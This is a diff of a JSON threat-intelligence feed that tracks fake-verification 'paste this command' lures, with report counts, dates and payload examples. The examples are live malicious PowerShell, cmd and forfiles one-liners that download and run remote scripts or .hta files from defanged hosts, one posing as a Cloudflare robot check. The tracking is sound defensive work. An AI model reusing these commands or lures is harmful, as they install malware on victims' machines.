@@ -628,11 +628,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
-    "ReportCount": 107,
-    "FirstSeen": "2026-12-08T14:59:48.984000+00:00",
+    "ReportCount": 106,
+    "FirstSeen": "2026-12-08T20:51:26.714000+00:00",
     "LastSeen": "2026-12-15T12:56:45.059000+00:00",
     "ReportIds": [
-      "cmxetsfn206d50oml2zvtvasc",
       "cmxf6cmro00u90oml15w2l5wl",
       "cmxf6ds2f00ve0omlfy27ii5s",
       "cmxf6dv7e00zj0oml4t1fa4v6",
@@ -928,9 +927,9 @@
   {
     "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 19,
+    "ReportCount": 20,
     "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
-    "LastSeen": "2026-12-15T14:08:48.879000+00:00",
+    "LastSeen": "2026-12-15T14:52:05.422000+00:00",
     "ReportIds": [
       "cmxk8m35c079g0oml37l900v8",
       "cmxkjtmiv07c70omlzt30433v",
@@ -950,7 +949,8 @@
       "cmxochju016oq0omljw06p0bl",
       "cmxopg611176c0omlmtn4n92i",
       "cmxoqhk6h17bd0omlmxkdsflx",
-      "cmxos1t4917g60omln35qvp8m"
+      "cmxos1t4917g60omln35qvp8m",
+      "cmxotlgmo17h50omlm0m5st7v"
     ],
     "PayloadExamples": [
       "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
@@ -1020,20 +1020,6 @@
     ],
     "PayloadExamples": [
       "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";"
-    ]
-  },
-  {
-    "Pattern": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-08T14:59:34.958000+00:00",
-    "LastSeen": "2026-12-11T13:26:10.470000+00:00",
-    "ReportIds": [
-      "cmxets4tj06cm0oml21ruuleo",
-      "cmxj0rkcs05p30omll6ni6z5f"
-    ],
-    "PayloadExamples": [
-      "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
     ]
   },
   {
@@ -1489,6 +1475,19 @@
     ],
     "PayloadExamples": [
       "cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr 'https://serviceverifcaptcho[.]com/tos2.js' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P"
+    ]
+  },
+  {
+    "Pattern": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-11T13:26:10.470000+00:00",
+    "LastSeen": "2026-12-11T13:26:10.470000+00:00",
+    "ReportIds": [
+      "cmxj0rkcs05p30omll6ni6z5f"
+    ],
+    "PayloadExamples": [
+      "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
     ]
   },
   {
